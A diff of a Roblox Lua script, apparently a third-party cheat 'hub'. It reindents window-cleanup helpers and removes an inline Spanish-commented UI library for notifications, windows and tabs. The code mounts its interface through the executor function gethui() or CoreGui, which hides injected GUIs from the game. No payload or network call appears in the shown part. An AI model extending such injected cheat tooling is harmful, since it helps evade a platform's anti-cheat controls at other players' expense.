@@ -12,1437 +12,574 @@ local _v8 = _v1.LocalPlayer
 local _cleanup, _myGuiCache = nil, nil
 local _killFn = function() if _cleanup then _cleanup() end end
 local function getAllContainers()
-    local c = { _v4 }
-    local pg = _v8:FindFirstChild("PlayerGui")
-    if pg then table.insert(c, pg) end
-    if typeof(gethui) == "function" then
-        pcall(function() table.insert(c, gethui()) end) end
-    return c end
+ local c = { _v4 }
+ local pg = _v8:FindFirstChild("PlayerGui")
+ if pg then table.insert(c, pg) end
+ if typeof(gethui) == "function" then
+  pcall(function() table.insert(c, gethui()) end) end
+ return c end
 local function isThisHubScreen(gui)
-    if not gui or not gui:IsA("ScreenGui") then return false end
-    if gui.Name == "RobloxGui" then return false end
-    if gui.Name == "MobileButtonsGuiUXG" then return true end
-    if gui.Name == "MobileButtonsGui" then
-        for _, d in ipairs(gui:GetDescendants()) do
-            if d:IsA("TextButton") and d.Text and string.find(d.Text, "DASH", 1, true) then return true end end
-        return false end
-    for _, d in ipairs(gui:GetDescendants()) do
-        if d:IsA("TextLabel") and d.Text == HUB_NAME then return true end end
-    return false end
+ if not gui or not gui:IsA("ScreenGui") then return false end
+ if gui.Name == "RobloxGui" then return false end
+ if gui.Name == "MobileButtonsGuiUXG" then return true end
+ if gui.Name == "MobileButtonsGui" then
+  for _, d in ipairs(gui:GetDescendants()) do
+   if d:IsA("TextButton") and d.Text and string.find(d.Text, "DASH", 1, true) then return true end end
+  return false end
+ for _, d in ipairs(gui:GetDescendants()) do
+  if d:IsA("TextLabel") and d.Text == HUB_NAME then return true end end
+ return false end
 local function _myGui()
-    if _myGuiCache and _myGuiCache.Parent then return _myGuiCache end
-    for _, cont in ipairs(getAllContainers()) do
-        if cont then
-            for _, g in ipairs(cont:GetChildren()) do
-                if g:IsA("ScreenGui") and g.Name ~= "RobloxGui" and g.Name ~= "MobileButtonsGui" and g.Name ~= "MobileButtonsGuiUXG" then
-                    for _, d in ipairs(g:GetDescendants()) do
-                        if d:IsA("TextLabel") and d.Text == HUB_NAME then
-                            _myGuiCache = g
-                            return g end end end end end end
-    return nil end
+ if _myGuiCache and _myGuiCache.Parent then return _myGuiCache end
+ for _, cont in ipairs(getAllContainers()) do
+  if cont then
+   for _, g in ipairs(cont:GetChildren()) do
+    if g:IsA("ScreenGui") and g.Name ~= "RobloxGui" and g.Name ~= "MobileButtonsGui" and g.Name ~= "MobileButtonsGuiUXG" then
+     for _, d in ipairs(g:GetDescendants()) do
+      if d:IsA("TextLabel") and d.Text == HUB_NAME then
+       _myGuiCache = g
+       return g end end end end end end
+ return nil end
 local function destroyOldWindows(exceptGui, exceptBtn)
-    for _, container in ipairs(getAllContainers()) do
-        if container then
-            pcall(function()
-                for _, gui in ipairs(container:GetChildren()) do
-                    if gui ~= exceptGui and gui ~= exceptBtn and isThisHubScreen(gui) then gui:Destroy() end end end) end end end
+ for _, container in ipairs(getAllContainers()) do
+  if container then
+   pcall(function()
+    for _, gui in ipairs(container:GetChildren()) do
+     if gui ~= exceptGui and gui ~= exceptBtn and isThisHubScreen(gui) then gui:Destroy() end end end) end end end
 if type(_G[KILL_K]) == "function" then pcall(_G[KILL_K]) end
 _G[KILL_K] = _killFn
 pcall(function() if _G[GUI_K] then _G[GUI_K]:Destroy() end end)
 _G[GUI_K] = nil
 destroyOldWindows()
--- UI propia (sin WindUI, sin descargas)
-local _v9 = (function()
--- ===== ULTRAX UI (reemplazo ligero de WindUI, tema Amber) =====
--- API compatible: CreateWindow, SetToggleKey, Tag, Tab, SelectTab, OnDestroy, Destroy, Notify
--- Elementos: Toggle, Input, Button, Dropdown, Keybind, Divider
-local Players = game:GetService("Players")
-local UIS = game:GetService("UserInputService")
-local TS = game:GetService("TweenService")
-local LP = Players.LocalPlayer
-
-local UI = {}
-
--- ---------- Tema Amber ----------
-local C = {
-    BG0 = Color3.fromHex("#1c1003"), BG1 = Color3.fromHex("#3f210d"),
-    TEXT = Color3.fromHex("#fffbeb"), ICON = Color3.fromHex("#f59e0b"),
-    PH = Color3.fromHex("#e6b125"), TOG0 = Color3.fromHex("#d97706"), TOG1 = Color3.fromHex("#f59e0b"),
-    ITEM = Color3.fromHex("#3A2E22"), WHITE = Color3.new(1, 1, 1),
-}
-local FONT_ID = "rbxassetid://12187365364"
-local _fonts = {}
-local function FF(w)
-    if _fonts[w] then return _fonts[w] end
-    local ok, f = pcall(function() return Font.new(FONT_ID, Enum.FontWeight[w]) end)
-    if not ok or not f then f = Font.fromEnum(Enum.Font.GothamMedium) end
-    _fonts[w] = f
-    return f
-end
-
-local ICONS = {
-    ["solar:running-bold"] = "🏃", ["solar:map-point-bold"] = "📍", ["solar:settings-bold"] = "⚙️",
-    ["solar:code-bold"] = "</>", ["solar:bolt-bold"] = "⚡", ["solar:shield-bold"] = "🛡️",
-    ["lucide:panda"] = "😼",
-}
-
--- ---------- Utilidades ----------
-local function New(class, props, kids)
-    local o = Instance.new(class)
-    local isGui = o:IsA("GuiObject")
-    if isGui then
-        o.BorderSizePixel = 0
-        if class == "Frame" or class == "TextButton" or class == "ScrollingFrame" then o.BackgroundColor3 = C.WHITE end
-    end
-    if o:IsA("GuiButton") then o.AutoButtonColor = false end
-    if class == "TextLabel" or class == "TextButton" or class == "TextBox" then
-        o.FontFace = FF("Medium"); o.TextColor3 = C.TEXT
-    end
-    local parent
-    if props then
-        for k, v in pairs(props) do
-            if k == "Parent" then parent = v else o[k] = v end
-        end
-    end
-    if kids then for _, k in ipairs(kids) do k.Parent = o end end
-    if parent then o.Parent = parent end
-    return o
-end
-local function Corner(r) return New("UICorner", { CornerRadius = UDim.new(0, r) }) end
-local function Pad(t, l, r, b)
-    return New("UIPadding", { PaddingTop = UDim.new(0, t), PaddingLeft = UDim.new(0, l or t), PaddingRight = UDim.new(0, r or l or t), PaddingBottom = UDim.new(0, b or t) })
-end
-local function List(dir, pad, ha, va)
-    return New("UIListLayout", {
-        FillDirection = dir or Enum.FillDirection.Vertical, SortOrder = Enum.SortOrder.LayoutOrder,
-        Padding = UDim.new(0, pad or 0),
-        HorizontalAlignment = ha or Enum.HorizontalAlignment.Left, VerticalAlignment = va or Enum.VerticalAlignment.Top,
-    })
-end
-local function Grad(c0, c1, rot)
-    return New("UIGradient", { Color = ColorSequence.new(c0, c1), Rotation = rot or 0 })
-end
-local function tw(o, t, p, style, dir)
-    pcall(function()
-        TS:Create(o, TweenInfo.new(t, style or Enum.EasingStyle.Quint, dir or Enum.EasingDirection.Out), p):Play()
-    end)
-end
-local function safe(f, ...)
-    if type(f) ~= "function" then return end
-    local ok, e = pcall(f, ...)
-    if not ok then warn("[UltraXUI] " .. tostring(e)) end
-end
-local function textColorFor(c)
-    local br = 0.299 * c.R + 0.587 * c.G + 0.114 * c.B
-    if br > 0.62 then return Color3.fromRGB(20, 20, 20) end
-    return C.WHITE
-end
-local function viewport()
-    local cam = workspace.CurrentCamera
-    return cam and cam.ViewportSize or Vector2.new(1280, 720)
-end
-local function mount(gui)
-    local ok = pcall(function()
-        if typeof(gethui) == "function" then gui.Parent = gethui() else gui.Parent = game:GetService("CoreGui") end
-    end)
-    if not ok or not gui.Parent then
-        pcall(function() gui.Parent = game:GetService("CoreGui") end)
-    end
-    if not gui.Parent then gui.Parent = LP:WaitForChild("PlayerGui") end
-end
-local function newGui(name, order)
-    return New("ScreenGui", { Name = name, ResetOnSpawn = false, IgnoreGuiInset = true, DisplayOrder = order,
-        ZIndexBehavior = Enum.ZIndexBehavior.Sibling })
-end
-local function killOld()
-    local conts = {}
-    pcall(function() if typeof(gethui) == "function" then conts[#conts + 1] = gethui() end end)
-    pcall(function() conts[#conts + 1] = game:GetService("CoreGui") end)
-    pcall(function() conts[#conts + 1] = LP:FindFirstChild("PlayerGui") end)
-    for _, c in ipairs(conts) do
-        pcall(function()
-            for _, g in ipairs(c:GetChildren()) do
-                if g.Name == "UltraXUI" or g.Name == "UltraXUI_Dd" or g.Name == "UltraXUI_Nt" then g:Destroy() end
-            end
-        end)
-    end
-end
-local function drawX(parent, size, color)
-    local h = New("Frame", { Size = UDim2.fromOffset(size, size), AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, .5, 0), BackgroundTransparency = 1, Parent = parent })
-    for _, r in ipairs({ 45, -45 }) do
-        New("Frame", { Size = UDim2.new(1, 0, 0, 2), AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, .5, 0), Rotation = r, BackgroundColor3 = color, Parent = h }, { Corner(1) })
-    end
-    return h
-end
-local function iconLabel(icon, size, parent, order)
-    if not icon then return nil end
-    local t = ICONS[icon] or (not icon:find(":") and icon) or "•"
-    return New("TextLabel", { Text = t, Size = UDim2.fromOffset(16, 16), BackgroundTransparency = 1, TextSize = size or 14,
-        TextColor3 = C.ICON, FontFace = FF("SemiBold"), LayoutOrder = order or 0, Parent = parent })
-end
-
--- ---------- Notificaciones ----------
-local notifGui, notifHolder
-function UI:Notify(cfg)
-    cfg = cfg or {}
-    if not notifGui or not notifGui.Parent then
-        notifGui = newGui("UltraXUI_Nt", 3)
-        notifHolder = New("Frame", { Position = UDim2.new(1, -29, 0, 56), AnchorPoint = Vector2.new(1, 0), Size = UDim2.new(0, 300, 1, -156),
-            BackgroundTransparency = 1, Parent = notifGui },
-            { List(nil, 8, Enum.HorizontalAlignment.Center, Enum.VerticalAlignment.Bottom), Pad(0, 0, 0, 29) })
-        mount(notifGui)
-    end
-    local dur = cfg.Duration or 5
-    local slot = New("Frame", { Size = UDim2.new(1, 0, 0, 0), BackgroundTransparency = 1, Parent = notifHolder })
-    local card = New("Frame", { Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, Position = UDim2.new(2, 0, 1, 0),
-        AnchorPoint = Vector2.new(0, 1), BackgroundTransparency = 0.05, Parent = slot }, { Corner(18), Grad(C.BG0, C.BG1, 90) })
-    local clip = New("Frame", { Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 1, ClipsDescendants = true, Parent = card }, { Corner(18) })
-    local bar = New("Frame", { Size = UDim2.new(1, 0, 1, 0), BackgroundColor3 = C.WHITE, BackgroundTransparency = 0.95, Parent = clip })
-    local body = New("Frame", { Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, Parent = card },
-        { Pad(14), List(nil, 5) })
-    New("TextLabel", { Text = tostring(cfg.Title or "Notification"), Size = UDim2.new(1, -30, 0, 0), AutomaticSize = Enum.AutomaticSize.Y,
-        TextWrapped = true, TextXAlignment = Enum.TextXAlignment.Left, BackgroundTransparency = 1, TextSize = 18, FontFace = FF("SemiBold"), LayoutOrder = 1, Parent = body })
-    if cfg.Content then
-        New("TextLabel", { Text = tostring(cfg.Content), Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y,
-            TextWrapped = true, TextXAlignment = Enum.TextXAlignment.Left, BackgroundTransparency = 1, TextSize = 15, TextTransparency = 0.4, LayoutOrder = 2, Parent = body })
-    end
-    local closed = false
-    local function close()
-        if closed then return end
-        closed = true
-        tw(slot, 0.35, { Size = UDim2.new(1, 0, 0, -8) })
-        tw(card, 0.4, { Position = UDim2.new(2, 0, 1, 0) })
-        task.delay(0.4, function() pcall(function() slot:Destroy() end) end)
-    end
-    local x = New("TextButton", { Size = UDim2.fromOffset(24, 24), AnchorPoint = Vector2.new(1, 0), Position = UDim2.new(1, -8, 0, 8), BackgroundTransparency = 1, Text = "", Parent = card })
-    drawX(x, 12, C.WHITE)
-    x.MouseButton1Click:Connect(close)
-    task.spawn(function()
-        task.wait()
-        tw(slot, 0.4, { Size = UDim2.new(1, 0, 0, card.AbsoluteSize.Y) })
-        tw(card, 0.4, { Position = UDim2.new(0, 0, 1, 0) })
-        tw(bar, dur, { Size = UDim2.new(0, 0, 1, 0) }, Enum.EasingStyle.Linear)
-        task.wait(dur)
-        close()
-    end)
-end
-
--- ---------- Ventana ----------
-function UI:CreateWindow(cfg)
-    cfg = cfg or {}
-    killOld()
-    local W = { Title = cfg.Title or "Window", Closed = false, Destroyed = false, Tabs = {}, _conns = {}, _order = 0 }
-    local size = cfg.Size or UDim2.fromOffset(580, 460)
-    local baseW, baseH = size.X.Offset, size.Y.Offset
-    local vp = viewport()
-    local scale = math.clamp(math.min((vp.X - 80) / baseW, (vp.Y - 80) / baseH), 0.3, 1)
-    local curScale = scale
-    local function conn(c) W._conns[#W._conns + 1] = c; return c end
-
-    local gui = newGui("UltraXUI", 1)
-    local ddGui = newGui("UltraXUI_Dd", 2)
-
-    -- R: contenedor sin escala (posición/tamaño reales); M: ventana con UIScale
-    local R = New("Frame", { AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, .5, 0),
-        Size = UDim2.fromOffset(baseW * scale, baseH * scale), BackgroundTransparency = 1, Parent = gui })
-    local M = New("Frame", { Size = UDim2.fromOffset(baseW, baseH), BackgroundTransparency = 1, Parent = R })
-    local S = New("UIScale", { Scale = scale, Parent = M })
-    New("Frame", { Name = "Bg", Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = cfg.Transparent and 0.15 or 0, Parent = M },
-        { Corner(16), Grad(C.BG0, C.BG1, 90) })
-
-    -- Barra superior
-    local Top = New("Frame", { Name = "Topbar", Size = UDim2.new(1, 0, 0, 52), BackgroundTransparency = 1, Parent = M })
-    local Left = New("Frame", { Position = UDim2.new(0, 18, 0, 0), Size = UDim2.new(0, 0, 1, 0), AutomaticSize = Enum.AutomaticSize.X, BackgroundTransparency = 1, Parent = Top },
-        { List(nil, 0, nil, Enum.VerticalAlignment.Center) })
-    New("TextLabel", { Name = "Title", Text = W.Title, AutomaticSize = Enum.AutomaticSize.XY, BackgroundTransparency = 1, TextSize = 16,
-        FontFace = FF("SemiBold"), TextXAlignment = Enum.TextXAlignment.Left, LayoutOrder = 1, Parent = Left })
-    if cfg.Author then
-        New("TextLabel", { Name = "Author", Text = cfg.Author, AutomaticSize = Enum.AutomaticSize.XY, BackgroundTransparency = 1, TextSize = 13,
-            TextTransparency = 0.35, TextXAlignment = Enum.TextXAlignment.Left, LayoutOrder = 2, Parent = Left })
-    end
-    local TagsF = New("Frame", { Position = UDim2.new(0, 160, 0, 0), Size = UDim2.new(0, 200, 1, 0), BackgroundTransparency = 1, ClipsDescendants = true, Parent = Top },
-        { List(Enum.FillDirection.Horizontal, 7, nil, Enum.VerticalAlignment.Center) })
-    local function layoutTags()
-        local s = S.Scale
-        local x = 18 + Left.AbsoluteSize.X / s + 14
-        local w = Top.AbsoluteSize.X / s - x - 142
-        TagsF.Position = UDim2.new(0, x, 0, 0)
-        TagsF.Size = UDim2.new(0, math.max(0, w), 1, 0)
-    end
-    conn(Left:GetPropertyChangedSignal("AbsoluteSize"):Connect(layoutTags))
-    conn(Top:GetPropertyChangedSignal("AbsoluteSize"):Connect(layoutTags))
-    task.defer(layoutTags)
-
-    local Btns = New("Frame", { AnchorPoint = Vector2.new(1, .5), Position = UDim2.new(1, -8, .5, 0), Size = UDim2.new(0, 0, 0, 36), AutomaticSize = Enum.AutomaticSize.X,
-        BackgroundTransparency = 1, Parent = Top }, { List(Enum.FillDirection.Horizontal, 9, nil, Enum.VerticalAlignment.Center) })
-    local function topBtn(order, cb, draw)
-        local b = New("TextButton", { Size = UDim2.fromOffset(36, 36), BackgroundTransparency = 1, Text = "", LayoutOrder = order, Parent = Btns }, { Corner(9) })
-        draw(b)
-        b.MouseEnter:Connect(function() tw(b, 0.1, { BackgroundTransparency = 0.93 }) end)
-        b.MouseLeave:Connect(function() tw(b, 0.1, { BackgroundTransparency = 1 }) end)
-        b.MouseButton1Click:Connect(cb)
-        return b
-    end
-
-    -- Barra lateral y panel
-    local Side = New("ScrollingFrame", { Position = UDim2.new(0, 0, 0, 52), Size = UDim2.new(0, 200, 1, -52), BackgroundTransparency = 1, ScrollBarThickness = 0,
-        CanvasSize = UDim2.new(0, 0, 0, 0), AutomaticCanvasSize = Enum.AutomaticSize.Y, ScrollingDirection = Enum.ScrollingDirection.Y, Parent = M },
-        { Pad(0, 7, 7, 7), List(nil, 6) })
-    local Bar = New("Frame", { Position = UDim2.new(0, 200, 0, 52), Size = UDim2.new(1, -200, 1, -52), BackgroundTransparency = 1, Parent = M })
-    local Panel = New("Frame", { Size = UDim2.new(1, -7, 1, -7), BackgroundTransparency = 0.95, ClipsDescendants = true, Parent = Bar }, { Corner(9) })
-
-    -- Asa de arrastre (debajo) y asa de redimensión (esquina)
-    local pill = New("Frame", { Size = UDim2.new(0, 160, 0, 4), AnchorPoint = Vector2.new(.5, 0), Position = UDim2.new(.5, 0, 1, 4), BackgroundTransparency = 0.8, Parent = M }, { Corner(99) })
-    local pillBtn = New("TextButton", { Size = UDim2.new(1, 12, 1, 12), AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, .5, 0), BackgroundTransparency = 1, Text = "", Parent = pill })
-    local rzClip = New("Frame", { Size = UDim2.fromOffset(20, 20), AnchorPoint = Vector2.new(1, 1), Position = UDim2.new(1, 3, 1, 3), BackgroundTransparency = 1, ClipsDescendants = true, Parent = M })
-    New("Frame", { Size = UDim2.fromOffset(36, 36), Position = UDim2.fromOffset(-18, -18), BackgroundTransparency = 1, Parent = rzClip },
-        { Corner(18), New("UIStroke", { Thickness = 3, Color = C.WHITE, Transparency = 0.8 }) })
-    local rzBtn = New("TextButton", { Size = UDim2.new(1, 10, 1, 10), BackgroundTransparency = 1, Text = "", Parent = rzClip })
-
-    -- Arrastre / redimensión
-    local function startDrag(input, onMove)
-        local start = input.Position
-        local c1, c2
-        c1 = UIS.InputChanged:Connect(function(i)
-            if i.UserInputType == Enum.UserInputType.MouseMovement or i.UserInputType == Enum.UserInputType.Touch then
-                onMove(i.Position - start)
-            end
-        end)
-        c2 = UIS.InputEnded:Connect(function(i)
-            if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
-                if c1 then c1:Disconnect() end
-                if c2 then c2:Disconnect() end
-            end
-        end)
-        conn(c1); conn(c2)
-    end
-    local function isPress(i) return i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch end
-    local fullscreen, prev = false, nil
-    local function bindMove(h)
-        conn(h.InputBegan:Connect(function(i)
-            if not isPress(i) or fullscreen then return end
-            local p0 = R.Position
-            startDrag(i, function(d)
-                R.Position = UDim2.new(p0.X.Scale, p0.X.Offset + d.X, p0.Y.Scale, p0.Y.Offset + d.Y)
-            end)
-        end))
-    end
-    bindMove(Top); bindMove(pillBtn)
-    local canResize = cfg.Resizable ~= false
-    conn(rzBtn.InputBegan:Connect(function(i)
-        if not isPress(i) or fullscreen or not canResize then return end
-        local w0, h0 = M.Size.X.Offset, M.Size.Y.Offset
-        startDrag(i, function(d)
-            local s = S.Scale
-            local w = math.clamp(w0 + d.X / s, 560, 850)
-            local h = math.clamp(h0 + d.Y / s, 350, 560)
-            M.Size = UDim2.fromOffset(w, h)
-            R.Size = UDim2.fromOffset(w * s, h * s)
-        end)
-    end))
-
-    -- Abrir / cerrar
-    local OB
-    function W:Open()
-        if W.Destroyed then return end
-        W.Closed = false
-        R.Visible = true
-        S.Scale = curScale * 0.92
-        tw(S, 0.2, { Scale = curScale })
-        if OB then OB.Visible = false end
-    end
-    function W:Close()
-        if W.Destroyed or W.Closed then return end
-        W.Closed = true
-        W:_closeDropdown()
-        tw(S, 0.12, { Scale = curScale * 0.92 })
-        task.delay(0.12, function() if W.Closed then R.Visible = false end end)
-        if OB and cfg.OpenButton ~= false and (not cfg.OpenButton or cfg.OpenButton.Enabled ~= false) then OB.Visible = true end
-    end
-    function W:Toggle() if W.Closed then W:Open() else W:Close() end end
-    function W:SetToggleKey(k) W.ToggleKey = k end
-    conn(UIS.InputBegan:Connect(function(i, gp)
-        if gp or not W.ToggleKey then return end
-        if i.UserInputType == Enum.UserInputType.Keyboard and i.KeyCode == W.ToggleKey then W:Toggle() end
-    end))
-
-    -- Botones superiores
-    topBtn(1, function() W:Close() end, function(b)
-        New("Frame", { Size = UDim2.fromOffset(14, 2), AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, .5, 0), BackgroundColor3 = C.ICON, Parent = b }, { Corner(1) })
-    end)
-    topBtn(2, function()
-        local s = S.Scale
-        if not fullscreen then
-            fullscreen = true
-            prev = { pos = R.Position, w = M.Size.X.Offset, h = M.Size.Y.Offset, s = curScale }
-            local v = viewport()
-            curScale = 1; S.Scale = 1
-            M.Size = UDim2.fromOffset(v.X, v.Y); R.Size = UDim2.fromOffset(v.X, v.Y)
-            R.Position = UDim2.new(.5, 0, .5, 0)
-        else
-            fullscreen = false
-            curScale = prev.s; S.Scale = curScale
-            M.Size = UDim2.fromOffset(prev.w, prev.h)
-            R.Size = UDim2.fromOffset(prev.w * curScale, prev.h * curScale)
-            R.Position = prev.pos
-        end
-    end, function(b)
-        New("Frame", { Size = UDim2.fromOffset(13, 13), AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, .5, 0), BackgroundTransparency = 1, Parent = b },
-            { Corner(3), New("UIStroke", { Thickness = 2, Color = C.ICON }) })
-    end)
-
-    -- Diálogo de cierre
-    local closing = false
-    local function confirmClose()
-        if closing then return end
-        closing = true
-        local ov = New("TextButton", { Size = UDim2.new(1, 0, 1, 0), BackgroundColor3 = Color3.new(0, 0, 0), BackgroundTransparency = 0.5, Text = "", ZIndex = 50, Parent = M }, { Corner(16) })
-        local card = New("Frame", { Size = UDim2.fromOffset(320, 0), AutomaticSize = Enum.AutomaticSize.Y, AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, .5, 0),
-            ZIndex = 51, Parent = ov }, { Corner(20), Grad(Color3.fromHex("#2b1405"), C.BG1, 90), Pad(18), List(nil, 10) })
-        New("TextLabel", { Text = "Close Window", Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, TextSize = 20,
-            FontFace = FF("SemiBold"), TextXAlignment = Enum.TextXAlignment.Left, ZIndex = 52, LayoutOrder = 1, Parent = card })
-        New("TextLabel", { Text = "Do you want to close this window? You will not be able to open it again.", Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y,
-            BackgroundTransparency = 1, TextSize = 15, TextTransparency = 0.3, TextWrapped = true, TextXAlignment = Enum.TextXAlignment.Left, ZIndex = 52, LayoutOrder = 2, Parent = card })
-        local row = New("Frame", { Size = UDim2.new(1, 0, 0, 40), BackgroundTransparency = 1, ZIndex = 52, LayoutOrder = 3, Parent = card }, { List(Enum.FillDirection.Horizontal, 8) })
-        local function dbtn(txt, col, tr, cb)
-            local b = New("TextButton", { Size = UDim2.new(.5, -4, 1, 0), BackgroundColor3 = col, BackgroundTransparency = tr, Text = txt, TextSize = 16,
-                FontFace = FF("SemiBold"), ZIndex = 53, Parent = row }, { Corner(12) })
-            b.MouseButton1Click:Connect(cb)
-        end
-        dbtn("Cancel", C.TEXT, 0.9, function() closing = false; ov:Destroy() end)
-        dbtn("Close Window", C.TOG0, 0, function() closing = false; W:Destroy() end)
-    end
-    topBtn(3, confirmClose, function(b) drawX(b, 14, C.ICON) end)
-
-    -- Botón flotante de apertura
-    do
-        local ob = cfg.OpenButton
-        if ob == nil or (type(ob) == "table" and ob.Enabled ~= false) then
-            ob = type(ob) == "table" and ob or {}
-            local col0 = C.ICON
-            pcall(function() col0 = ob.Color.Keypoints[1].Value end)
-            OB = New("Frame", { AnchorPoint = Vector2.new(.5, .5), Position = UDim2.new(.5, 0, 0, 28), Size = UDim2.new(0, 0, 0, 44), AutomaticSize = Enum.AutomaticSize.X,
-                BackgroundColor3 = Color3.new(0, 0, 0), BackgroundTransparency = 0.25, Visible = false, Parent = gui },
-                { New("UICorner", { CornerRadius = ob.CornerRadius or UDim.new(1, 0) }),
-                  New("UIStroke", { Thickness = ob.StrokeThickness or 1, Color = col0, ApplyStrokeMode = Enum.ApplyStrokeMode.Border }),
-                  New("UIScale", { Scale = ob.Scale or 1 }) })
-            local inner = New("Frame", { Size = UDim2.new(0, 0, 1, 0), AutomaticSize = Enum.AutomaticSize.X, BackgroundTransparency = 1, Parent = OB },
-                { List(Enum.FillDirection.Horizontal, 0, nil, Enum.VerticalAlignment.Center) })
-            local drag = New("TextButton", { Size = UDim2.fromOffset(44, 44), BackgroundTransparency = 1, Text = "✥", TextSize = 22, TextColor3 = C.ICON, LayoutOrder = 1, Parent = inner })
-            New("Frame", { Size = UDim2.new(0, 1, 0, 24), BackgroundTransparency = 0.9, LayoutOrder = 2, Parent = inner })
-            local open = New("TextButton", { Size = UDim2.new(0, 0, 1, 0), AutomaticSize = Enum.AutomaticSize.X, BackgroundTransparency = 1, Text = ob.Title or "Open", TextSize = 17,
-                LayoutOrder = 3, Parent = inner }, { Pad(0, 16, 16, 0) })
-            open.MouseButton1Click:Connect(function() W:Open() end)
-            if ob.Draggable ~= false then
-                conn(drag.InputBegan:Connect(function(i)
-                    if not isPress(i) then return end
-                    local p0 = OB.Position
-                    startDrag(i, function(d)
-                        OB.Position = UDim2.new(p0.X.Scale, p0.X.Offset + d.X, p0.Y.Scale, p0.Y.Offset + d.Y)
-                    end)
-                end))
-            end
-        end
-    end
-
-    -- Tags
-    function W:Tag(t)
-        t = t or {}
-        local col = t.Color or Color3.fromHex("#696969")
-        local f = New("Frame", { Size = UDim2.new(0, 0, 0, 26), AutomaticSize = Enum.AutomaticSize.X, BackgroundColor3 = col, BackgroundTransparency = 0, Parent = TagsF },
-            { Corner(13), Pad(0, 10, 10, 0), List(Enum.FillDirection.Horizontal, 5, nil, Enum.VerticalAlignment.Center),
-              New("UIStroke", { Thickness = 1, Color = C.WHITE, Transparency = t.Border and 0.75 or 1 }) })
-        local tc = textColorFor(col)
-        local ic = iconLabel(t.Icon, 14, f, 1)
-        if ic then ic.TextColor3 = tc end
-        New("TextLabel", { Text = t.Title or "Tag", AutomaticSize = Enum.AutomaticSize.XY, BackgroundTransparency = 1, TextSize = 14, FontFace = FF("SemiBold"), TextColor3 = tc, LayoutOrder = 2, Parent = f })
-        return f
-    end
-
-    -- Menú desplegable compartido
-    local ddOpen
-    function W:_closeDropdown() if ddOpen then pcall(ddOpen.Close, ddOpen) end end
-    local ddMounted = false
-    local function ensureDd() if not ddMounted then ddMounted = true; mount(ddGui) end end
-
-    -- Pestañas
-    local function selectTab(t)
-        for _, o in ipairs(W.Tabs) do
-            local sel = (o == t)
-            o.Container.Visible = sel
-            tw(o.Btn, 0.12, { BackgroundTransparency = sel and 0.93 or 1 })
-            tw(o.Title, 0.12, { TextTransparency = sel and 0 or 0.4 })
-            o.Stroke.Transparency = sel and 0.8 or 1
-        end
-        W.Selected = t
-        W:_closeDropdown()
-    end
-    function W:SelectTab(i) local t = W.Tabs[i]; if t then selectTab(t) end end
-
-    function W:Tab(tc)
-        tc = tc or {}
-        local T = { Title = tc.Title or "Tab", _order = 0 }
-        T.Btn = New("TextButton", { Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundColor3 = C.TEXT, BackgroundTransparency = 1, Text = "",
-            LayoutOrder = #W.Tabs + 1, Parent = Side }, { Corner(9) })
-        T.Stroke = New("UIStroke", { Thickness = 1, Color = C.WHITE, Transparency = 1, Parent = T.Btn })
-        local row = New("Frame", { Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, Parent = T.Btn },
-            { List(Enum.FillDirection.Horizontal, 9, nil, Enum.VerticalAlignment.Center) })
-        New("UIPadding", { PaddingTop = UDim.new(0, 10), PaddingBottom = UDim.new(0, 10), PaddingLeft = UDim.new(0, 11), PaddingRight = UDim.new(0, 11), Parent = T.Btn })
-        local hasIcon = iconLabel(tc.Icon, 14, row, 1) ~= nil
-        T.Title = New("TextLabel", { Text = T.Title, Size = UDim2.new(1, hasIcon and -25 or 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, TextSize = 15,
-            TextTransparency = 0.4, TextXAlignment = Enum.TextXAlignment.Left, TextWrapped = true, LayoutOrder = 2, Parent = row })
-        T.Container = New("ScrollingFrame", { Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 1, ScrollBarThickness = 0, CanvasSize = UDim2.new(0, 0, 0, 0),
-            AutomaticCanvasSize = Enum.AutomaticSize.Y, ScrollingDirection = Enum.ScrollingDirection.Y, Visible = false, Parent = Panel },
-            { Pad(20), List(nil, 6, Enum.HorizontalAlignment.Center) })
-        W.Tabs[#W.Tabs + 1] = T
-        T.Btn.MouseButton1Click:Connect(function() selectTab(T) end)
-        if #W.Tabs == 1 then selectTab(T) end
-        function T:Select() selectTab(T) end
-
-        local function nextOrder() T._order = T._order + 1; return T._order end
-
-        -- Cuerpo base de un elemento
-        local function element(o)
-            local colored = o.Color ~= nil
-            local props = { Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundColor3 = colored and o.Color or C.TEXT,
-                BackgroundTransparency = colored and 0.05 or 0.93, LayoutOrder = nextOrder(), Parent = T.Container }
-            local E
-            if o.Click then props.Text = ""; E = New("TextButton", props) else E = New("Frame", props) end
-            Corner(16).Parent = E
-            Pad(13).Parent = E
-            local tc2 = colored and textColorFor(o.Color) or C.TEXT
-            local Cn = New("Frame", { Size = UDim2.new(1, -(o.Offset or 0), 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, Parent = E })
-            local center = o.Justify == "Center"
-            local Tt, Dd
-            if center then
-                List(nil, 6, Enum.HorizontalAlignment.Center, Enum.VerticalAlignment.Center).Parent = Cn
